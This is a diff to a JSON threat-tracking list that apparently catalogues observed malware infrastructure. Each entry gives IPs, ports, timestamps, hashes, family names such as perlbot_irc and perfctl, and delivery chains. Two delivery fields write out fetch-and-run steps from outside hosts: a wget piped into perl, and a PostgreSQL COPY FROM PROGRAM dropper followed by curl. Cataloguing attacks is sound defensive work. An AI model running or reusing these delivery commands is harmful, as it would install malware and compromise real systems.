@@ -275,5 +275,16 @@
     "family": "perlbot_irc",
     "delivery": "SSH exec -> wget -qO - http://139.59.105.251/wei | perl",
     "status": "not_probed"
+  },
+  {
+    "ip": "169.58.53.74",
+    "port": 40208,
+    "first_seen": "2026-12-08T19:28:59Z",
+    "source_ip": "154.16.112.232",
+    "context": "postgresql_copy_program_perfctl",
+    "binary_sha256": "d5e229bed52a31897591fa479613bfca3de4fccb572db8cefdab6b8e912365cd",
+    "family": "perfctl",
+    "delivery": "COPY FROM PROGRAM -> sh dropper -> curl -A curl/7.74.9 http://74.207.235.70/promocioni4.php",
+    "status": "not_probed"
   }
 ]
